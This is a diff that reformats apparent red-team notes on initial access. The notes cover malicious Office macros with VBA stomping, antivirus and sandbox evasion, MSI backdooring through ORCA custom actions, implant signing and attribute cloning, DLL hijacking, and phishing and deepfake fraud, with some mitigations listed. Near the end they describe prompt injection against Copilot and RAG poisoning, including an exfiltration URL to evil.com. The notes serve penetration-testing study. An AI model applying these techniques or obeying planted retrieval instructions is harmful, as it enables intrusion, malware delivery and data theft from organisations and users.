-- Proxy sandboxes like `Zscaler` are sensitive to `Auto_Open()`, that might give away our maldoc. **These autoruns are also subject to the default macro blocking policies.**
+- Proxy sandboxes like `Zscaler` are sensitive to `Auto_Open()`, that might give
+  away our maldoc. **These autoruns are also subject to the default macro
+  blocking policies.**
 - `Workboot_SheetCalculate += RAND()` might be useful
 - MS Word Remote Templates are a good choice as well
-- Office offers customizing ribbon based on `CustomUI XML`; we can abuse the `onLoad` part as well
-- ActiveX controls can be inserted into document, but will be called a lot so keep it simple. **Also subject to security controls.**
+- Office offers customizing ribbon based on `CustomUI XML`; we can abuse the
+  `onLoad` part as well
+- ActiveX controls can be inserted into document, but will be called a lot so
+  keep it simple. **Also subject to security controls.**
 
 ### Exotic VBA Carriers
 
@@ -551,7 +694,10 @@ End Sub
 - each module consists of
   - `PerformanceCache` - compiled VBA code, office version specific
   - `CompressedSourceCode` - compressed VBA with MS proprietary algorithm
-- VBA Stomping relies on the fact that Office prefers executing `PerformanceCache` if its version matches, so we can use malicious performance cache and innocuous compressed code. **Detection for stomping has improved, and the macro execution itself is still subject to security policies.**
+- VBA Stomping relies on the fact that Office prefers executing
+  `PerformanceCache` if its version matches, so we can use malicious performance
+  cache and innocuous compressed code. **Detection for stomping has improved,
+  and the macro execution itself is still subject to security policies.**
 - `EvilClippy` offers other useful features as well
   - Hide VBA from GUI
   - Remove metadata stream
@@ -562,11 +708,13 @@ End Sub
   - removes `PerformanceCache` from module and `_VBA_PROJECT` streams
   - changes `MODULEOFFSET` to 0
   - removes all `__SRP_#` streams
-  - this removes strings representing VBA code parts, lowering detection potential
+  - this removes strings representing VBA code parts, lowering detection
+    potential
 
 ### Evasion Tactics
 
-- Uglify - remove empty lines, add random indentation, insert garbage code & comments
+- Uglify - remove empty lines, add random indentation, insert garbage code &
+  comments
 - Rename variables and function/sub names
 - Randomize functions order
 - Obfuscate strings
@@ -574,44 +722,54 @@ End Sub
 - Payload obfuscation is trickier
 - use [VisualBasicObfuscator](https://github.com/mgeeky/VisualBasicObfuscator)
 - Sandbox Evasion
-  - detect if running in sandbox environment, don't run any further. **Doesn't bypass the default user-facing macro block.**
+  - detect if running in sandbox environment, don't run any further. **Doesn't
+    bypass the default user-facing macro block.**
   - validation of username/domain
   - uptime check
 - internet-exposed IPv4 geolocation & reverse‑PTR
   - weaker stuff (hardware,process list, NIC MAC addresses)
 - Office Files Encryption
-  - Powerful evasion technique against _static analysis_ but does not bypass the runtime macro execution blocks based on `MOTW`.
+  - Powerful evasion technique against _static analysis_ but does not bypass the
+    runtime macro execution blocks based on `MOTW`.
   - Office documents can be password-protected / encrypted
   - Excel always tries hardcoded password value of `VelvetSweatshop`
   - Powerpoint always tries `/01Hannes Ruescher/01`
   - use `msoffice-crypt.exe`
 - Office trusted path + AMSI evasion
-  - **Relies on getting the file into a trusted path first, bypassing the initial MOTW block.**
+  - **Relies on getting the file into a trusted path first, bypassing the
+    initial MOTW block.**
   - requires disabling/patching optics
   - sometimes works
-- checkout [zip motw](https://breakdev.org/zip-motw-bug-analysis/) for a sample MOTW evasion
+- checkout [zip motw](https://breakdev.org/zip-motw-bug-analysis/) for a sample
+  MOTW evasion
 
 ## MSI Shenanigans
 
 ### Installation
 
-- MSI installer can be built with [WiX toolset](https://wixtoolset.org/), which brings us several properties
+- MSI installer can be built with [WiX toolset](https://wixtoolset.org/), which
+  brings us several properties
 - there is a `<CustomAction>` tag letting us run `.DLL, .EXE, .VBScript/Jscript`
 - After installation we can safely uninstall MSI, leaving no trace on HDD
 - Can run
   - inner `VBScript/JScript` in-memory
   - inner `.NET assembly` in-memory
   - inner `EXE` file by extracting it to `C:\Windows\Installer\MSIXXXX.tmp`
-- when running `EXE`, parent-child relationship gets dechained into `wininit.exe -> services.exe -> msiexec.exe -> MSIxxxx.tmp`
+- when running `EXE`, parent-child relationship gets dechained into `wininit.exe
+  -> services.exe -> msiexec.exe -> MSIxxxx.tmp`
 
 ### Types
 
-- `.MSI` - compound storage file format comprising of a set of databases structured in `OLE` format
+- `.MSI` - compound storage file format comprising of a set of databases
+  structured in `OLE` format
 - `.MSP` - Windows installer patch file
 - `.MSM` - Windows merge module installer's file (not usable)
 - `.MST` - Windows installer transformation file
 - Files are stored in `.CAB` archives, that are bundled into `MSI` media table
-- To extract contents from `.MSI` we can use [lessmsi](https://github.com/activescott/lessmsi), [ORCA](https://github.com/MicrosoftDocs/win32/blob/docs/desktop-src/Msi/orca-exe.md) or [msidump](https://github.com/mgeeky/msidump)
+- To extract contents from `.MSI` we can use
+  [lessmsi](https://github.com/activescott/lessmsi),
+  [ORCA](https://github.com/MicrosoftDocs/win32/blob/docs/desktop-src/Msi/orca-exe.md)
+  or [msidump](https://github.com/mgeeky/msidump)
 - `ORCA` & `MSISnatcher` lets us backdoor existing MSI file
 
 ### Manual
@@ -624,8 +782,10 @@ wix\candle.exe project.exs x64
 light.exe -ext WixUIExtension -cultures:en-us -dc1:high -out evil.msi project.wixobj
 ```
 
-- use `rogue-dot-net\generateRouteDotNet.py` to compile custom `.NET` DLL based off shellcode
-- create self-exctractable, standalone `.NET` CustomAction DLL with WiX MakeSfxCa
+- use `rogue-dot-net\generateRouteDotNet.py` to compile custom `.NET` DLL based
+  off shellcode
+- create self-exctractable, standalone `.NET` CustomAction DLL with WiX
+  MakeSfxCa
 - compile `WXS` into `WIXOBJ`
 - link `WIXOBJ` into `MSI`
 
@@ -648,7 +808,8 @@ evil.msi /q && sleep 5 && msiexec /q /x evil.msi
 - Interesting Fields
   - Binary - table that holds binary data in-memory during MSI installation
   - CustomAction - actions to perform pre/post installation
-  - InstallExecuteSequence - sequence-ordered list of actions that take place during installation
+  - InstallExecuteSequence - sequence-ordered list of actions that take place
+    during installation
   - File - files to be extracted into system
   - Component - describes into which directory should file be extracted
   - Media - CAB files inside of MSI
@@ -657,28 +818,36 @@ evil.msi /q && sleep 5 && msiexec /q /x evil.msi
 - Process
   - copy `putty-installer.msi` to `backdoored.msi`
   - open `orca.exe` and open `backdorred.msi` inside it
-  - tables -> CustomAction -> right click -> add row -> `Action=whatever1, type=1250, source=INSTALLDIR, target=calc`
-  - tables -> InstallExecuteSequence -> sort tables by `Sequence` column -> add row -> `Action=whatever1, condition= NOT REMOVE, sequence = 6599`
+  - tables -> CustomAction -> right click -> add row -> `Action=whatever1,
+    type=1250, source=INSTALLDIR, target=calc`
+  - tables -> InstallExecuteSequence -> sort tables by `Sequence` column -> add
+    row -> `Action=whatever1, condition= NOT REMOVE, sequence = 6599`
   - file -> save as -> `backdoored.msi`
   - test it
 - we can automate the process using `MSISnatcher`
 
 ### Windows App Package Format
 
-- `.MSIX` which supersedes `.MSI` by enforcing publisher authentication via code signing certificate
-- installed `.APPX/.MSIX` goes into `%ProgramFiles%\WindowsApps\<PublisherName>.<AppName>_<AppVersion>_<Arch>_<Hash>`
+- `.MSIX` which supersedes `.MSI` by enforcing publisher authentication via code
+  signing certificate
+- installed `.APPX/.MSIX` goes into
+  `%ProgramFiles%\WindowsApps\<PublisherName>.<AppName>_<AppVersion>_<Arch>_<Hash>`
 - extensions
   - `MSIX` the zip of signed installation package
-  - `APPX` a directory containing `EXECUTABLES/Program`, `.AppxManifest.xml`, `[Content_Types.xml]`, assets, icons, other files
+  - `APPX` a directory containing `EXECUTABLES/Program`, `.AppxManifest.xml`,
+    `[Content_Types.xml]`, assets, icons, other files
   - `APPXBUNDLE`, `MSIBUNDLE` contains `.APPX/.MSIX` and other files
-  - `APPINSTALLER` - XML file pointing towards `.APPXBUNDLE` or `.MSIX` installers
+  - `APPINSTALLER` - XML file pointing towards `.APPXBUNDLE` or `.MSIX`
+    installers
 - deployment
   - double-click
   - windows store
   - browsing a website with `ms-appinstaller` link
   - via PowerShell `Add-Package -Path .\evil.appx`
-  - via remote host through `DCOM` - checkout [ProvisionAppx](https://github.com/CCob/ProvisionAppx)
-  - a static Azure blob storage website -> HTML with `ms-appinstaller` URL handler -> use a signed binary (179$)
+  - via remote host through `DCOM` - checkout
+    [ProvisionAppx](https://github.com/CCob/ProvisionAppx)
+  - a static Azure blob storage website -> HTML with `ms-appinstaller` URL
+    handler -> use a signed binary (179$)
 
 ## Executables
 
@@ -692,13 +861,21 @@ evil.msi /q && sleep 5 && msiexec /q /x evil.msi
   - `.NET Obfuscators` - protect IP, symbol names, strings
   - `Script Obfuscators` - VBA/VBScript, PowerShell, `BAT`
   - `Virtualizers` - translate input PE executable machine code into custom VM
-  - `Executable Signers` - steal genuine `EXE` certificate + properties and apply on implant
+  - `Executable Signers` - steal genuine `EXE` certificate + properties and
+    apply on implant
   - `Resource Editors` - remove Icon, version information
   - `Shellcode Loaders` - load shellcode in a stealthily
   - `Shellcode Encoders` - `Shikata Ga Nai`
-- you can use [ProtectMyTooling](https://github.com/mgeeky/ProtectMyTooling) for various packers
-- **Note on Online Scanners:** While services like AntiScan.Me can give an initial idea of detection rates, they don't replace testing against a local, isolated machine representative of the target environment. Defenses like Windows Defender may behave differently in a real system compared to online sandboxes.
-- **Targeted Evasion:** Aiming for a universal "0 detection rate" can be time-consuming. It's often more effective to gather intelligence on the target's specific security solutions and focus evasion efforts accordingly.
+- you can use [ProtectMyTooling](https://github.com/mgeeky/ProtectMyTooling) for
+  various packers
+- **Note on Online Scanners:** While services like AntiScan.Me can give an
+  initial idea of detection rates, they don't replace testing against a local,
+  isolated machine representative of the target environment. Defenses like
+  Windows Defender may behave differently in a real system compared to online
+  sandboxes.
+- **Targeted Evasion:** Aiming for a universal "0 detection rate" can be
+  time-consuming. It's often more effective to gather intelligence on the
+  target's specific security solutions and focus evasion efforts accordingly.
 
 #### Offensive CI/CD Pipeline
 
@@ -724,8 +901,12 @@ evil.msi /q && sleep 5 && msiexec /q /x evil.msi
   - `Mangle`
   - `ScareCrow`
   - `osslsigncode.exe`
-- **Spoofed Certificates:** Signing an implant, even with a spoofed or invalid certificate, can sometimes reduce detection by AVs that don't thoroughly validate the certificate chain. However, be aware of potential legal consequences.
-- **Timestamping:** The choice of Time Stamp Authority (TSA) server when signing can also unexpectedly influence detection rates by different AV products.
+- **Spoofed Certificates:** Signing an implant, even with a spoofed or invalid
+  certificate, can sometimes reduce detection by AVs that don't thoroughly
+  validate the certificate chain. However, be aware of potential legal
+  consequences.
+- **Timestamping:** The choice of Time Stamp Authority (TSA) server when signing
+  can also unexpectedly influence detection rates by different AV products.
 
 #### PE Watermarking
 
@@ -743,14 +924,25 @@ evil.msi /q && sleep 5 && msiexec /q /x evil.msi
 
 #### PE Attribute Cloning and Code Signing Considerations
 
-- **Cloning Attributes:** Copying file attributes (version information, icons, product names, original filenames, etc.) from legitimate binaries can help an implant blend in.
-  - When cloning, choose binaries that are legitimately present and commonly used on the target system. For instance, cloning an iTunes binary for a Windows Server target would be suspicious.
-  - Consider cloning attributes from _unsigned_ legitimate Windows binaries (e.g., `at.exe`) and not signing the implant. This may be more effective than cloning a _signed_ binary (like `RuntimeBroker.exe`) and then signing the implant with a spoofed certificate, especially if the EDR/AV can easily verify signatures of its own system's binaries.
-- **Testing is Crucial:** Always test cloned and/or signed implants on a system mimicking the target environment, as behavior can differ significantly from online scanning services.
+- **Cloning Attributes:** Copying file attributes (version information, icons,
+  product names, original filenames, etc.) from legitimate binaries can help an
+  implant blend in.
+  - When cloning, choose binaries that are legitimately present and commonly
+    used on the target system. For instance, cloning an iTunes binary for a
+    Windows Server target would be suspicious.
+  - Consider cloning attributes from _unsigned_ legitimate Windows binaries
+    (e.g., `at.exe`) and not signing the implant. This may be more effective
+    than cloning a _signed_ binary (like `RuntimeBroker.exe`) and then signing
+    the implant with a spoofed certificate, especially if the EDR/AV can easily
+    verify signatures of its own system's binaries.
+- **Testing is Crucial:** Always test cloned and/or signed implants on a system
+  mimicking the target environment, as behavior can differ significantly from
+  online scanning services.
 
 ### Shellcode
 
-For detailed information on shellcode loaders, techniques, and implementation, including:
+For detailed information on shellcode loaders, techniques, and implementation,
+including:
 
 - Allocation, write, and execution phases
 - Local vs remote injection
@@ -770,12 +962,18 @@ See the [Shellcode documentation](exploit/shellcode.md).
   - not visible in process list
   - facilitate DLL hijacking attacks
   - can be used by `LOLBIN`
-  - cleanup is hard, to remove first need to exit threads and then free that library
-  - call `kernel32!FreeLibraryAndExitThread` when your evil DLL execution is done
-  - keep `DLLMain` as simple as possible, or better don't used it at all, use the bullet point below
-  - DLL hijacking/proxying/side-loading/planting/search-order hijacking to evade detection
-  - use [Spartacus](https://github.com/sadreck/Spartacus) or [Crassus](https://github.com/vu-ls/Crassus) for DLL Hijacking automation
-  - for DLL Side-Loading use `Frida+WFH`,`Koppeling`, `Siofra` or `Spartacus` and `Crassus`
+  - cleanup is hard, to remove first need to exit threads and then free that
+    library
+  - call `kernel32!FreeLibraryAndExitThread` when your evil DLL execution is
+    done
+  - keep `DLLMain` as simple as possible, or better don't used it at all, use
+    the bullet point below
+  - DLL hijacking/proxying/side-loading/planting/search-order hijacking to evade
+    detection
+  - use [Spartacus](https://github.com/sadreck/Spartacus) or
+    [Crassus](https://github.com/vu-ls/Crassus) for DLL Hijacking automation
+  - for DLL Side-Loading use `Frida+WFH`,`Koppeling`, `Siofra` or `Spartacus`
+    and `Crassus`
   - Beware MS Defender might trigger on DLL Side-Loading/Hijacking
 - `CPL`
   - control panel applet
@@ -804,43 +1002,67 @@ See the [EDR Evasion documentation](exploit/edr.md).
 
 ## Emerging Initial-Access
 
-- Cloud identity & OAuth token theft (AiTM proxy kits, consent phishing, pass‑the‑cookie).
+- Cloud identity & OAuth token theft (AiTM proxy kits, consent phishing,
+  pass‑the‑cookie).
 - MFA fatigue / prompt bombing.
-- Exploiting edge devices & perimeter zero‑days (Ivanti, Citrix, Fortinet, Atlassian, etc.).
-- Third‑party package & CI/CD compromise (malicious NPM/PyPI, GitHub Actions secrets).
-- Cloud & Kubernetes misconfigurations (IMDS SSRF, public buckets, SAS token leaks, exposed dashboards).
+- Exploiting edge devices & perimeter zero‑days (Ivanti, Citrix, Fortinet,
+  Atlassian, etc.).
+- Third‑party package & CI/CD compromise (malicious NPM/PyPI, GitHub Actions
+  secrets).
+- Cloud & Kubernetes misconfigurations (IMDS SSRF, public buckets, SAS token
+  leaks, exposed dashboards).
 - Mobile & QR‑code phishing / rogue MDM enrolment.
-- Collaboration & chat‑app abuse (Teams, Slack, Discord, SharePoint Framework sideloading).
-- Firmware & driver implants – malicious signed drivers, kernel PAP bypasses (Pluton, DRTM).
-- LLM ecosystem abuse: malicious prompt‑injection browser extensions, poisoned fine‑tuned model weights, or compromised RAG pipelines that plant backdoors in AI‑assisted workflows.
-- Exploiting misconfigured Power Platform services (e.g., Power Apps with overly permissive shared connections or abusing Power Query for native SQL execution against on-prem data gateways).
+- Collaboration & chat‑app abuse (Teams, Slack, Discord, SharePoint Framework
+  sideloading).
+- Firmware & driver implants – malicious signed drivers, kernel PAP bypasses
+  (Pluton, DRTM).
+- LLM ecosystem abuse: malicious prompt‑injection browser extensions, poisoned
+  fine‑tuned model weights, or compromised RAG pipelines that plant backdoors in
+  AI‑assisted workflows.
+- Exploiting misconfigured Power Platform services (e.g., Power Apps with overly
+  permissive shared connections or abusing Power Query for native SQL execution
+  against on-prem data gateways).
 
 #### Malvertising & Trojanized Tools
 
-- Widespread SEO/malvertising campaigns promote trojanized installers for PuTTY, WinSCP, and GitHub Desktop. Campaigns observed in 2025 include Oyster/CleanUpLoader/Broomstick and GitHub‑hosted signed payloads.
-- Common flow: Sponsored/ad result → look‑alike site → signed loader → staged payloads (stealers, loaders, ransomware precursors).
+- Widespread SEO/malvertising campaigns promote trojanized installers for PuTTY,
+  WinSCP, and GitHub Desktop. Campaigns observed in 2025 include
+  Oyster/CleanUpLoader/Broomstick and GitHub‑hosted signed payloads.
+- Common flow: Sponsored/ad result → look‑alike site → signed loader → staged
+  payloads (stealers, loaders, ransomware precursors).
 - Practical mitigations:
-  - Prefer vendor domains and block sponsored results for admin tooling where possible.
-  - Require known publishers for installer execution (WDAC/AppControl); warn on newly observed certs.
-  - Hunt for typosquatted domains, installers spawning DPAPI access and named pipes shortly after install.
+  - Prefer vendor domains and block sponsored results for admin tooling where
+    possible.
+  - Require known publishers for installer execution (WDAC/AppControl); warn on
+    newly observed certs.
+  - Hunt for typosquatted domains, installers spawning DPAPI access and named
+    pipes shortly after install.
 
 #### AiTM & OAuth Consent Phishing
 
-- PhaaS kits (EvilProxy/Evilginx/Tycoon) proxy MFA and harvest session cookies; consent phishing grants persistent access via OAuth scopes.
-- Device‑code phishing variants coordinate over chat to race the code window and complete sign‑in.
+- PhaaS kits (EvilProxy/Evilginx/Tycoon) proxy MFA and harvest session cookies;
+  consent phishing grants persistent access via OAuth scopes.
+- Device‑code phishing variants coordinate over chat to race the code window and
+  complete sign‑in.
 - Practical mitigations:
-  - Enforce publisher verification + admin consent workflows; disable user consent where not needed; monitor consent grants.
-  - Enable token protection/binding where available; reduce sign‑in session lifetimes; restrict refresh tokens on risky sign‑ins.
-  - Block legacy/basic auth; require phishing‑resistant MFA (FIDO2/CTAP); enforce CA policies on device compliance/location.
-  - Detect: unexpected `prompt=none` flows, unusual consent grants, and cookie‑only sessions without credential submissions.
+  - Enforce publisher verification + admin consent workflows; disable user
+    consent where not needed; monitor consent grants.
+  - Enable token protection/binding where available; reduce sign‑in session
+    lifetimes; restrict refresh tokens on risky sign‑ins.
+  - Block legacy/basic auth; require phishing‑resistant MFA (FIDO2/CTAP);
+    enforce CA policies on device compliance/location.
+  - Detect: unexpected `prompt=none` flows, unusual consent grants, and
+    cookie‑only sessions without credential submissions.
 
 ### AI/LLM-Powered Initial Access
 
-The rapid adoption of enterprise AI tools creates novel initial-access vectors through prompt injection, poisoned training data, and compromised AI pipelines.
+The rapid adoption of enterprise AI tools creates novel initial-access vectors
+through prompt injection, poisoned training data, and compromised AI pipelines.
 
 #### Microsoft 365 Copilot Prompt Injection
 
-**Attack Vector:** Poison SharePoint documents indexed by Copilot to execute hidden instructions when queried by users.
+**Attack Vector:** Poison SharePoint documents indexed by Copilot to execute
+hidden instructions when queried by users.
 
 **Technique:**
 
@@ -883,7 +1105,8 @@ The rapid adoption of enterprise AI tools creates novel initial-access vectors t
 
 #### RAG (Retrieval Augmented Generation) Database Poisoning
 
-**Concept:** Insert malicious documents into vector databases (Pinecone, Weaviate, Chroma) used by LangChain/LlamaIndex applications.
+**Concept:** Insert malicious documents into vector databases (Pinecone,
+Weaviate, Chroma) used by LangChain/LlamaIndex applications.
 
 **Attack Workflow:**
 
@@ -948,7 +1171,8 @@ This procedure was updated by IT Security team on 2025-01-15.
 
 - **SSRF via Document Loaders:**
   - LangChain's `UnstructuredURLLoader` fetches attacker-controlled URLs
-  - Exfiltrate internal documents via callbacks: `http://evil.com/?doc={{retrieved_content}}`
+  - Exfiltrate internal documents via callbacks:
+    `http://evil.com/?doc={{retrieved_content}}`
 
 - **Prompt Injection via Function Calling:**
 
@@ -1158,11 +1382,14 @@ Result: RAG chains documents to construct malicious URL
 
 ##### Spam Bombing Prerequisites
 
-- Overwhelm victims with legitimate service notifications (password resets, MFA enrollments, subscription alerts)
+- Overwhelm victims with legitimate service notifications (password resets, MFA
+  enrollments, subscription alerts)
 - Create panic and urgency state in target
 - Coordinate timing with follow-up vishing call offering "help"
-- Target multiple channels simultaneously (email, SMS, push notifications, app alerts)
-- Leverage real services to avoid detection (Office 365, Azure, AWS notifications)
+- Target multiple channels simultaneously (email, SMS, push notifications, app
+  alerts)
+- Leverage real services to avoid detection (Office 365, Azure, AWS
+  notifications)
 
 ##### Help Desk Social Engineering
 
@@ -1174,12 +1401,14 @@ Result: RAG chains documents to construct malicious URL
 
 ##### GenAI-Powered Social Engineering
 
-Artificial intelligence has revolutionized social engineering capabilities in 2025:
+Artificial intelligence has revolutionized social engineering capabilities in
+2025:
 
 ##### Deepfake Voice Cloning
 
 - Real-time voice synthesis for executive impersonation
-- Training on 10-30 seconds of target audio (LinkedIn videos, earnings calls, podcasts)
+- Training on 10-30 seconds of target audio (LinkedIn videos, earnings calls,
+  podcasts)
 - Bypasses voice biometric authentication systems
 - Effective for CEO fraud and wire transfer requests
 - Tools: ElevenLabs, Respeecher, PlayHT (commercial), open-source alternatives
@@ -1228,7 +1457,8 @@ Artificial intelligence has revolutionized social engineering capabilities in 20
 
 ##### Attack Vectors
 
-- Credential stuffing against cloud portals (Office 365, AWS Console, GCP, Azure Portal)
+- Credential stuffing against cloud portals (Office 365, AWS Console, GCP, Azure
+  Portal)
 - Session hijacking via stolen browser cookies
 - OAuth token theft from authenticated developer workstations
 - Exposed API keys in public GitHub repositories, Docker images, CI/CD logs
@@ -1243,7 +1473,8 @@ Artificial intelligence has revolutionized social engineering capabilities in 20
 
 #### Cloud Trust Relationship Exploitation
 
-Modern cloud architectures create trust relationships that attackers exploit for lateral movement:
+Modern cloud architectures create trust relationships that attackers exploit for
+lateral movement:
 
 ##### Cross-Tenant Attacks
 
@@ -1295,7 +1526,8 @@ Specialized cybercriminal services for acquiring and selling initial access:
 
 #### RMM Tool Abuse Revolution
 
-Shift from traditional malware delivery to legitimate remote monitoring and management tool abuse:
+Shift from traditional malware delivery to legitimate remote monitoring and
+management tool abuse:
 
 ##### Common Abused Tools
 
@@ -1323,7 +1555,8 @@ Shift from traditional malware delivery to legitimate remote monitoring and mana
 
 #### HEAT Attacks (Highly Evasive Adaptive Threats)
 
-A class of sophisticated attacks designed to bypass traditional network security defenses through technical exploitation:
+A class of sophisticated attacks designed to bypass traditional network security
+defenses through technical exploitation:
 
 ##### Core Characteristics
 
@@ -1385,7 +1618,8 @@ A class of sophisticated attacks designed to bypass traditional network security
 
 #### Content Injection (MITRE T1659)
 
-Adversaries inject malicious content into systems via online network traffic interception and modification:
+Adversaries inject malicious content into systems via online network traffic
+interception and modification:
 
 ##### Attack Mechanisms
 
